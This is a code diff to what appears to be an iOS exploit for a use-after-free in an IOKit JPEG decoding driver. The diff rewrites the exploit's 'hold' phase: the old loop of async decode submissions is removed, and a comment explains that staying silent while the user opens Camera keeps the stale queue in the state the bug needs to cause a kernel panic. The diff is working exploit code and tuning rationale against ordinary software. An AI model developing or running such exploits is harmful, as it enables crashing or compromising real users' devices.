@@ -3145,23 +3145,22 @@ NSString *ModJPEGCameraPrime(void) {
     // ---- phase 2: HOLD the state, keep pressure, wait for Camera ---------
     jpegUAFFlog(@">>> HOLDING - OPEN CAMERA NOW <<<");
     [out appendString:@">>> HOLDING - OPEN CAMERA NOW <<<\n"];
+    // HOLD WITHOUT SUBMITTING.  The public PoC's app primes and then goes quiet -
+    // the system suspends it when the user switches to Camera.  The previous
+    // attempt kept submitting async decodes during the hold, which keeps the
+    // driver healthy instead of leaving it in the state the bug needs, and no
+    // panic followed.  So: prime, then stay silent and let the stale queue sit.
     int held = 0;
-    for (int i = 0; i < 1500; i++) {          // ~3 minutes of holding
-        io_connect_t hc = 0;
-        if (IOServiceOpen(svc, mach_task_self(), 0, &hc) == KERN_SUCCESS && hc) {
-            for (int j = 0; j < 3; j++)
-                if (jpegAsyncDecode(hc, sID, dID, W, H, 0xC0DE + j) == KERN_SUCCESS)
-                    held++;
-            IOServiceClose(hc);
-        }
-        // repeat the marker often so it is unmissable in the stream
-        if ((i + 1) % 25 == 0) {
+    for (int i = 0; i < 180; i++) {           // ~3 minutes of SILENCE
+        if ((i + 1) % 15 == 0) {
             NSString *l = [NSString stringWithFormat:
-                           @">>> HOLDING - OPEN CAMERA NOW <<<  (%d held)", held];
+                           @">>> HOLDING (silent) - OPEN CAMERA NOW <<<  t+%ds",
+                           (i + 1) / 6];
             jpegUAFFlog(l); [out appendFormat:@"%@\n", l];
         }
-        usleep(50000);
+        usleep(100000);
     }
+    held = 0;
     jpegUAFFlog(@"hold window closed");
     [out appendString:@"hold window closed\n"];
 
